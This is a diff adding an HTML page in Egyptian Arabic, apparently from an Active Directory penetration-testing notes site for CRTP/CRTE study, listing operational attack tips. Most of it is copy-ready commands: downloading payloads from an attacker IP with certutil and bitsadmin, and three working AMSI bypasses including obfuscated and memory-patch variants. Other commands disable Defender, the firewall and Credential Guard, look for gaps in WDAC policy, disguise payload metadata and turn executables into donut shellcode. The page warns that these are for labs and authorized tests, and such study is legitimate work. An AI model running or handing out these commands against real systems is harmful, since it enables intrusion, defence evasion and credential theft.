@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Operational Tips | نوتات AD</title>
+<meta name="description" content="تحميل الأدوات ونقلها والـ pivoting والتعامل مع الحمايات. هتحتاجها في كل مرحلة.">
+<link rel="alternate" hreflang="en" href="en/AD-Operational-Tips.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Operational Tips | نوتات AD">
+<meta property="og:description" content="تحميل الأدوات ونقلها والـ pivoting والتعامل مع الحمايات. هتحتاجها في كل مرحلة.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Operational-Tips.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Operational-Tips.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li class="cur"><a class="stop" href="AD-Operational-Tips.html" aria-current="page" dir="ltr">Operational Tips</a><ol class="toc"><li><a href="#AD-Operational-Tips-s2">مفتاح OPSEC</a></li><li><a href="#AD-Operational-Tips-s3">1. تحميل الأدوات (Loading)</a></li><li><a href="#AD-Operational-Tips-s4">2. نقل الأدوات (Tool Transfer)</a></li><li><a href="#AD-Operational-Tips-s5">3. Pivoting عبر الفايروول (portproxy)</a></li><li><a href="#AD-Operational-Tips-s6">4. تجميل الجلسة (Session Cosmetics)</a></li><li><a href="#AD-Operational-Tips-s7">5. التحويلات والترميز (Conversions &amp; Encoding)</a></li><li><a href="#AD-Operational-Tips-s8">6. التعامل مع الحمايات (AMSI / AV / WDAC / Credential Guard / EDR)</a><ol><li><a href="#AD-Operational-Tips-s9">6.1 AMSI Bypass</a></li><li><a href="#AD-Operational-Tips-s10">6.2 تعطيل Defender / Firewall</a></li><li><a href="#AD-Operational-Tips-s11">6.3 Credential Guard</a></li><li><a href="#AD-Operational-Tips-s12">6.4 WDAC (Windows Defender Application Control)</a></li><li><a href="#AD-Operational-Tips-s13">6.5 فحص الـ EDR</a></li><li><a href="#AD-Operational-Tips-s14">6.6 Masquerading و Shellcode</a></li><li><a href="#AD-Operational-Tips-s15">6.7 تخطّي AppLocker / Application Whitelisting</a></li></ol></li><li><a href="#AD-Operational-Tips-s17">7. تجميع Credentials سريعًا</a></li><li><a href="#AD-Operational-Tips-s18">8. صلاحيات وحسابات</a></li><li><a href="#AD-Operational-Tips-s19">9. PowerShell Remoting لـ IP (TrustedHosts)</a></li><li><a href="#AD-Operational-Tips-s20">10. إيجاد ملفات JEA / تذاكر / أدوات</a></li><li><a href="#AD-Operational-Tips-s21">مراجع وأدوات التخطّي (Bypass Tooling)</a></li></ol></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Operational-Tips-s1">Active Directory – Operational Tips &amp; Toolkit</h1>
+<p class="need b0"><span>محتاج تبدأ وإنت:</span> في أي مرحلة</p>
+
+<blockquote>
+<p class="k k-intro">نوتة الحاجات العملية اللي بتستخدمها طول الوقت في CRTP / CRTE‏:‏ تحميل الأدوات بـ OPSEC‏،‏ نقلها بين الأجهزة‏،‏ الـ pivoting عبر الفايروول‏،‏ التحويلات (hash / ccache / base64)‏،‏ والتعامل مع الحمايات (AMSI / Defender / WDAC / Credential Guard / EDR)‏،‏ وتجميعات credentials سريعة‏.‏</p>
+<p class="k k-warn"><strong>تحذير‏:‏</strong> الأوامر اللي بتعطّل الحمايات (Defender / Credential Guard / Firewall) و الـ AMSI bypass <strong>بتتكتب في الـ event log وبتضعف الجهاز</strong>‏.‏ استخدمها في بيئة اللاب أو اختبار مصرّح بيه بس‏،‏ وافهم إنها <strong>صاخبة</strong> (<span class="sig high" role="img" aria-label="صاخب"></span>)‏.‏ الـ placeholders زي <code>&lt;AES256 key&gt;</code> و <code>&lt;password&gt;</code> و <code>&lt;attacker IP&gt;</code> بدّلها بقيمك‏.‏</p>
+</blockquote>
+<h3 id="AD-Operational-Tips-s2">مفتاح OPSEC <a class="anchor" href="#AD-Operational-Tips-s2" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الرمز</th>
+<th>المعنى</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>هادي — صعب الكشف</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>متوسط — ممكن يتسجّل</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>صاخب — بيتكشف بسهولة (MDI / SIEM / EDR)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Operational-Tips-s3"><span class="num">1‏.‏</span> تحميل الأدوات (Loading) <a class="anchor" href="#AD-Operational-Tips-s3" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/OmerYa/Invisi-Shell"><svg aria-hidden="true"><use href="#i-git"/></svg>OmerYa/Invisi-Shell</a>
+<a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">InviShell (Invisi-Shell) – بيعطّل الـ ScriptBlock/Module logging و AMSI للجلسة دي بس</bdi></span>
+C:\AD\Tools\InviShell\RunWithRegistryNonAdmin.bat       <span class="c"> # <bdi dir="rtl">من غير أدمن</bdi></span>
+C:\AD\Tools\InviShell\RunWithPathAsAdmin.bat            <span class="c"> # <bdi dir="rtl">بأدمن</bdi></span>
+
+<span class="c"># <bdi dir="rtl">AD Module (مايحتاجش يتسطّب – DLL بس)</bdi></span>
+Import-Module C:\AD\Tools\ADModule\ActiveDirectory\ActiveDirectory.psd1
+
+<span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+. C:\AD\Tools\PowerView.ps1</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> افتح <strong>InviShell الأول</strong> وبعدين حمّل PowerView جواه ‏←‏ الـ logging بيبقى معطّل للجلسة‏.‏ استخدم <strong>session منفصلة</strong> للـ AD Module عن PowerView عشان تفضل أهدى‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">نسخ InviShell لجهاز تاني (الـ DLL + الـ bat)</bdi></span>
+echo F | xcopy C:\AD\Tools\InviShell\InShellProf.dll \\SYS-DC.techsys.corp\C$\Users\Public\Downloads\InShellProf.dll /Y
+echo F | xcopy C:\AD\Tools\InviShell\RunWithPathAsAdmin.bat \\SYS-DC.techsys.corp\C$\Users\Public\Downloads\RunWithPathAsAdmin.bat /Y</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> InviShell أهدى طريقة لتشغيل PowerShell tooling‏.‏ نسخ ملفات عبر <code>C$</code> = <span class="sig med" role="img" aria-label="متوسط"></span> (Event 5145)‏.‏</p>
+<h2 id="AD-Operational-Tips-s4"><span class="num">2‏.‏</span> نقل الأدوات (Tool Transfer) <a class="anchor" href="#AD-Operational-Tips-s4" aria-label="لينك القسم ده">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">من جهازك الحالي لجهاز تاني (SMB)</bdi></span>
+echo F | xcopy C:\AD\Tools\Loader.exe \\SYS-DC\C$\Users\Public\Loader.exe /Y
+
+<span class="c"># <bdi dir="rtl">بـ credentials محلية لجهاز تاني (mount <i>←</i> copy <i>←</i> unmount)</bdi></span>
+net use x: \\us-mailmgmt\C$\Users\Public /user:us-mailmgmt\Administrator &lt;password&gt;
+echo F | xcopy C:\AD\Tools\Loader.exe x:\Loader.exe
+net use x: /d
+
+<span class="c"># <bdi dir="rtl">من ويب سيرفر بتاعك (HTTP)</bdi></span>
+bitsadmin /transfer job /priority normal http://&lt;attacker IP&gt;:8080/Loader.exe C:\Users\Public\Loader.exe
+certutil -urlcache -f http://&lt;attacker IP&gt;:8080/Loader.exe C:\Users\Public\Loader.exe</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>bitsadmin</code> بيستخدم خدمة BITS (أهدى شوية)‏،‏ و <code>certutil -urlcache</code> معروف وبيتكشف بسهولة‏.‏ <code>net use</code> بالـ creds المحلية بيفيد لما مفيش trust أو عايز حساب local admin على جهاز معيّن‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> <code>certutil</code> من أكتر الحاجات اللي بتترصد‏.‏ <span class="sig med" role="img" aria-label="متوسط"></span> <code>bitsadmin</code>‏.‏ فضّل SMB copy داخلي‏.‏</p>
+<h2 id="AD-Operational-Tips-s5"><span class="num">3‏.‏</span> Pivoting عبر الفايروول (portproxy) <a class="anchor" href="#AD-Operational-Tips-s5" aria-label="لينك القسم ده">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">افتح port محلي بيوصّل لخدمة جوه الشبكة (listen 8080 <i>→</i> forward لـ target:80)</bdi></span>
+netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=&lt;internal target IP&gt;
+
+<span class="c"># <bdi dir="rtl">شوف كل الـ port proxies</bdi></span>
+netsh interface portproxy show all
+
+<span class="c"># <bdi dir="rtl">امسح لما تخلص</bdi></span>
+netsh interface portproxy delete v4tov4 listenport=8080 listenaddress=0.0.0.0</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بتخلّي الجهاز اللي إنت عليه <strong>relay</strong>‏:‏ أي حد يكلّم <code>listenport</code> بتاعه بيتوصّل لـ <code>connectaddress:connectport</code>‏.‏ بيفيد عشان تعدّي من جهاز متاح لخدمة داخلية مش واصلها‏،‏ أو عشان tooling على جهاز يكلّم ويب سيرفر بتاعك عبر <code>127.0.0.1</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> بيعدّل إعدادات الشبكة على الجهاز‏،‏ ومحتاج أدمن‏.‏ امسح الـ rule بعد ما تخلص‏.‏</p>
+<h2 id="AD-Operational-Tips-s6"><span class="num">4‏.‏</span> تجميل الجلسة (Session Cosmetics) <a class="anchor" href="#AD-Operational-Tips-s6" aria-label="لينك القسم ده">#</a></h2>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">غيّر عنوان نافذة PowerShell</bdi></span>
+$host.ui.RawUI.WindowTitle = &quot;NAME&quot;
+$host.ui.RawUI.WindowTitle = &quot;$env:computername $env:username&quot;  <span class="c"> # <bdi dir="rtl">مفيد تعرف إنت فين</bdi></span>
+
+<span class="c"># <bdi dir="rtl">غيّر عنوان نافذة cmd</bdi></span>
+title NAME</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> مش تقنية هجوم‏،‏ بس بيساعدك متلغبطش بين كذا session مفتوحة لأجهزة/يوزرز مختلفين‏.‏</p>
+<h2 id="AD-Operational-Tips-s7"><span class="num">5‏.‏</span> التحويلات والترميز (Conversions &amp; Encoding) <a class="anchor" href="#AD-Operational-Tips-s7" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/gentilkiwi/kekeo"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/kekeo</a>
+<a class="tool" dir="ltr" href="https://github.com/skelsec/minikerberos"><svg aria-hidden="true"><use href="#i-git"/></svg>skelsec/minikerberos</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">باسورد <i>→</i> hash (NTLM / AES) بـ Rubeus</bdi></span>
+Rubeus.exe hash /password:&lt;password&gt; /user:&lt;DOMAIN\USER&gt; /domain:&lt;FULL.DOMAIN&gt;
+
+<span class="c"># <bdi dir="rtl">حمل credentials يوزر في متغيّر (عشان -Credential)</bdi></span>
+$SecPassword = ConvertTo-SecureString '&lt;password&gt;' -AsPlainText -Force
+$Cred = New-Object System.Management.Automation.PSCredential('essos\missandei', $SecPassword)
+
+<span class="c"># <bdi dir="ltr">ccache (Linux/impacket) → kirbi (Windows/Rubeus)</bdi></span>
+kekeo.exe &quot;misc::convert kirbi C:\path\ticket.ccache&quot; &quot;exit&quot;
+Minikerberos-ccache2kirbi.exe &lt;user&gt;@&lt;DOMAIN&gt;.ccache .
+
+<span class="c"># <bdi dir="rtl">رمّز محتوى ملف لـ Base64 (Unicode – جاهز لـ -EncodedCommand أو download cradle)</bdi></span>
+[Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes((Get-Content &quot;C:\AD\Tools\script.ps1&quot; -Raw)))
+
+<span class="c"># <bdi dir="rtl">حوّل ملف لـ ASCII (بيصلّح مشاكل الـ encoding في قوائم السيرفرات)</bdi></span>
+Get-Content InputFile | Set-Content -Encoding ascii OutputFile
+
+<span class="c"># <bdi dir="rtl">فك ضغط ZIP من سطر الأوامر (من غير أدوات)</bdi></span>
+tar -xf file.zip</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>Rubeus hash</code> بيطلّعلك الـ NTLM و AES128 و AES256 من الباسورد عشان تعمل OPtH بـ AES (أهدى من RC4)‏.‏ تحويل الـ ccache ↔ kirbi بيفيد لما تبدّل بين أدوات Linux (impacket / certipy) وأدوات Windows (Rubeus / Mimikatz)‏.‏</p>
+<h2 id="AD-Operational-Tips-s8"><span class="num">6‏.‏</span> التعامل مع الحمايات (AMSI / AV / WDAC / Credential Guard / EDR) <a class="anchor" href="#AD-Operational-Tips-s8" aria-label="لينك القسم ده">#</a></h2>
+<blockquote>
+<p><span class="sig high" role="img" aria-label="صاخب"></span> <strong>كل القسم ده صاخب‏.‏</strong> الأوامر اللي بتعطّل حماية بتترصد بوضوح‏.‏ موجودة هنا للمعرفة وبيئة اللاب‏.‏</p>
+</blockquote>
+<h3 id="AD-Operational-Tips-s9">6.1 AMSI Bypass <a class="anchor" href="#AD-Operational-Tips-s9" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/senzee1984/Amsi_Bypass_In_2023"><svg aria-hidden="true"><use href="#i-git"/></svg>senzee1984/Amsi_Bypass_In_2023</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">(أ) obfuscated – بيضبط amsiInitFailed = true</bdi></span>
+S`eT-It`em ( 'V'+'aR' + 'IA' + ('blE:1'+'q2') + ('uZ'+'x') ) ( [TYpE]( &quot;{1}{0}&quot;-F'F','rE' ) ) ; ( Get-varI`A`BLE ( ('1Q'+'2U') +'zX' ) -VaL ).&quot;A`ss`Embly&quot;.&quot;GET`TY`Pe&quot;(( &quot;{6}{3}{1}{4}{2}{0}{5}&quot; -f('Uti'+'l'),'A',('Am'+'si'),('.Man'+'age'+'men'+'t.'),('u'+'to'+'mation.'),'s',('Syst'+'em') ) ).&quot;g`etf`iElD&quot;( ( &quot;{0}{2}{1}&quot; -f('a'+'msi'),'d',('I'+'nitF'+'aile') ),( &quot;{2}{4}{0}{1}{3}&quot; -f ('S'+'tat'),'i',('Non'+'Publ'+'i'),'c','c,' )).&quot;sE`T`VaLUE&quot;( ${n`ULl},${t`RuE} )
+
+<span class="c"># <bdi dir="rtl">(ب) Base64 – بيدوّر على AmsiUtils / amsiInitFailed مرمّزين</bdi></span>
+[Ref].Assembly.GetType('System'+'.Management.Automation.'+$([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('QQBtAHMAaQBVAHQAaQBsAHMA')))).GetField($([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('YQBtAHMAaQBJAG4AaQB0AEYAYQBpAGwAZQBkAA=='))),'NonPublic,Static').SetValue($null,$true)
+
+<span class="c"># <bdi dir="rtl">(ج) Memory patch – بيكتب فوق الـ amsiContext (بيدوّر على *iUtils / *Context)</bdi></span>
+$a=[Ref].Assembly.GetTypes();Foreach($b in $a){if($b.Name -like &quot;*iUtils&quot;){$c=$b}};$d=$c.GetFields('NonPublic,Static');Foreach($e in $d){if($e.Name -like &quot;*Context&quot;){$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1)
+
+<span class="c"># <bdi dir="rtl">AMSI bypass جوه session بعيدة (Invoke-Command)</bdi></span>
+Invoke-Command -Scriptblock {&lt;AMSI bypass من فوق&gt;} -Session $sess</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل دي بتوقّف الـ AMSI من فحص اللي بعده في <strong>نفس الـ process</strong>‏.‏ الـ (أ) و (ب) بيضبطوا <code>amsiInitFailed</code>‏،‏ والـ (ج) بيعمل patch للذاكرة‏.‏ مايكروسوفت بتحدّث التواقيع‏،‏ فأي واحدة ممكن تتكشف ‏←‏ جرّب التانية أو استخدم InviShell بدالهم‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> تواقيع معروفة‏؛‏ بعضها بيترصد قبل ما يتنفّذ‏.‏ InviShell أهدى‏.‏</p>
+<h3 id="AD-Operational-Tips-s10">6.2 تعطيل Defender / Firewall <a class="anchor" href="#AD-Operational-Tips-s10" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Set-MpPreference -DisableRealtimeMonitoring $true
+Set-MpPreference -DisableIOAVProtection $true
+Set-MpPreference -DisableBehaviorMonitoring $true
+netsh advfirewall set allprofiles state off
+Set-ExecutionPolicy Unrestricted -Force
+reg add &quot;HKLM\SOFTWARE\Policies\Microsoft\Windows Defender&quot; /v DisableAntiSpyware /t REG_DWORD /d 1 /f</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بتقفل الـ real-time protection والـ firewall‏.‏ محتاجة أدمن‏،‏ و <strong>Tamper Protection</strong> (لو مفعّل) بيمنع <code>Set-MpPreference</code>‏.‏ <code>Set-ExecutionPolicy</code> مش حماية حقيقية (سهل تتعدّى) بس بتسهّل تشغيل scripts‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> Event 5001 (Defender اتقفل)‏،‏ وتغييرات الـ firewall بتتسجّل‏.‏ MDE بيرصد tampering‏.‏</p>
+<h3 id="AD-Operational-Tips-s11">6.3 Credential Guard <a class="anchor" href="#AD-Operational-Tips-s11" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) شغّال؟  (SecurityServicesRunning فيه 1 = Credential Guard)</bdi></span>
+(Get-CimInstance -ClassName Win32_DeviceGuard -Namespace root\Microsoft\Windows\DeviceGuard).SecurityServicesRunning
+<span class="c"># <bdi dir="rtl">{1} = شغّال   |   {0} = مقفول</bdi></span>
+
+<span class="c"># <bdi dir="rtl">2) مقفول بـ UEFI lock؟  (LsaCfgFlags = 2 يعني شغّال من غير UEFI lock <i>←</i> ينفع يتقفل)</bdi></span>
+reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v LsaCfgFlags
+
+<span class="c"># <bdi dir="rtl">3) اقفله (محتاج reboot)</bdi></span>
+reg add &quot;HKLM\SYSTEM\CurrentControlSet\Control\Lsa&quot; /v LsaCfgFlags /t REG_DWORD /d 0 /f
+reg add &quot;HKLM\SOFTWARE\Policies\Microsoft\Windows\DeviceGuard&quot; /v LsaCfgFlags /t REG_DWORD /d 0 /f
+shutdown /r /t 0</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> Credential Guard بيعزل الـ LSASS secrets في VBS فمتقدرش تعمل <code>sekurlsa::logonpasswords</code>‏.‏ لو <code>LsaCfgFlags = 2</code> (من غير UEFI lock) تقدر تقفله بالـ registry + reboot‏،‏ وبعد الـ reboot الـ credentials هتبقى في الذاكرة تاني‏.‏ لو UEFI lock‏،‏ مينفعش من الـ registry بس‏.‏ <strong>حتى مع Credential Guard</strong> تقدر تاخد <strong>service tickets</strong> (<code>sekurlsa::ekeys</code> / Kerberos) — بص على قسم Lateral Movement‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> reboot على DC/سيرفر = حاجة واضحة جدًا‏.‏</p>
+<h3 id="AD-Operational-Tips-s12">6.4 WDAC (Windows Defender Application Control) <a class="anchor" href="#AD-Operational-Tips-s12" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) مفعّل؟  (UsermodeCodeIntegrityPolicyEnforcementStatus: 2 = enforced, 0 = off)</bdi></span>
+(Get-CimInstance -ClassName Win32_DeviceGuard -Namespace root\Microsoft\Windows\DeviceGuard).UsermodeCodeIntegrityPolicyEnforcementStatus
+
+<span class="c"># <bdi dir="rtl">2) السياسات بتتخزّن هنا</bdi></span>
+<span class="c">#    <bdi dir="ltr">C:\Windows\System32\CodeIntegrity</bdi></span>
+<span class="c">#    <bdi dir="ltr">C:\Windows\System32\CodeIntegrity\CiPolicies\Active</bdi></span>
+
+<span class="c"># <bdi dir="rtl">3) حوّل الـ .bin لـ XML عشان تقرا الـ rules وتدوّر على &quot;Allow&quot; (CIPolicyParser.ps1)</bdi></span>
+ConvertFrom-CIPolicy -BinaryFilePath DG.bin.p7 -XmlFilePath policy.xml</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> WDAC بيحدّد أنهي executables/scripts مسموح تشتغل‏.‏ لو قريت السياسة ولقيت مسارات أو ناشرين <strong>Allowed</strong>‏،‏ تقدر تشغّل أدواتك من المسارات دي أو موقّعة بالناشرين دول (LOLBAS‏،‏ أو مجلدات زي <code>C:\Windows\Tasks</code>)‏.‏ الـ enforcement (2) مقابل audit (غير كده)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> قراءة السياسات enumeration هادية‏؛‏ تشغيل اللي متمنوع هو اللي بيترصد‏.‏</p>
+<h3 id="AD-Operational-Tips-s13">6.5 فحص الـ EDR <a class="anchor" href="#AD-Operational-Tips-s13" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PwnDexter/Invoke-EDRChecker"><svg aria-hidden="true"><use href="#i-git"/></svg>PwnDexter/Invoke-EDRChecker</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Invoke-EDRChecker                                  <span class="c"> # <bdi dir="rtl">الجهاز الحالي</bdi></span>
+Invoke-EDRChecker -Remote -ComputerName &lt;Computer&gt; <span class="c"> # <bdi dir="rtl">جهاز عن بُعد</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيدوّر على processes / services / DLLs / drivers معروفة لمنتجات EDR/AV عشان تعرف إنت قدّام إيه <strong>قبل</strong> ما تشغّل أدواتك‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> recon محلي‏،‏ بس بيقرا حاجات كتير‏.‏</p>
+<h3 id="AD-Operational-Tips-s14">6.6 Masquerading و Shellcode <a class="anchor" href="#AD-Operational-Tips-s14" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/electron/rcedit"><svg aria-hidden="true"><use href="#i-git"/></svg>electron/rcedit</a>
+<a class="tool" dir="ltr" href="https://github.com/TheWover/donut"><svg aria-hidden="true"><use href="#i-git"/></svg>TheWover/donut</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">غيّر الـ metadata (ProductName / FileDescription...) لأداتك عشان تبان legit</bdi></span>
+rcedit-x64.exe payload.exe --set-version-string &quot;ProductName&quot; &quot;&lt;product name&gt;&quot;
+
+<span class="c"># <bdi dir="rtl">حوّل EXE/DLL لـ shellcode (donut) عشان تحقنه في الذاكرة من غير ما تنزّل ملف</bdi></span>
+donut.exe -f 1 -p &quot;&lt;args&gt;&quot; -i executable.exe -o out.bin
+<span class="c"># <bdi dir="rtl">مثال: donut.exe -f 1 -p &quot;-sc -f --write nano.dmp&quot; -i nanodump.x64.exe -o nano.bin</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>rcedit</code> بيعدّل خصائص الملف عشان يبان برنامج عادي‏.‏ <code>donut</code> بيطلّع shellcode من executable عشان الـ in-memory execution (loaders / injection) من غير ما تكتب الـ EXE على القرص‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> تقنيات evasion‏؛‏ EDR الحديث بيرصد الحقن والـ unsigned modules‏.‏</p>
